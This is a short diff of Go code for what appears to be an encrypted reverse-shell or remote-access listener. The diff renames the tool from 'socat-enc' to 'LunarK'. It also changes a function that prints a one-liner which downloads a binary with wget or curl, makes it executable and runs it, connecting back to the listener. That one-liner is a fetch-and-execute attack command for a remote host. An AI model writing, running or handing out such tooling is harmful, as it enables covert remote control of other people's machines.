@@ -54,7 +54,7 @@ func runListen(args []string) (int, error) {
 		return 1, err
 	}
 
-	fmt.Printf("[*] socat-enc %s listening on %s\n", version, ln.Addr())
+	fmt.Printf("[*] LunarK %s listening on %s\n", version, ln.Addr())
 	fmt.Printf("[*] TLS 1.2+ with embedded certificate pin and token authentication\n")
 	fmt.Printf("[*] Embedded certificate SHA-256: %s\n", fingerprint)
 	fmt.Printf("[*] Remote one-liner:\n%s\n", buildOneLiner(*binaryURL, formatRemoteTarget(advert, *port)))
@@ -208,6 +208,6 @@ func formatRemoteTarget(advertise string, port int) string {
 func buildOneLiner(binaryURL, target string) string {
 	u := shellQuoteIfNeeded(binaryURL)
 	t := shellQuoteIfNeeded(target)
-	return fmt.Sprintf("(wget -qO /tmp/socat-enc %s || curl -fsSL %s -o /tmp/socat-enc) && chmod +x /tmp/socat-enc && /tmp/socat-enc %s",
+	return fmt.Sprintf("(wget -qO ./LunarK %s || curl -fsSL %s -o ./LunarK) && chmod +x ./LunarK && ./LunarK %s",
 		u, u, t)
 }
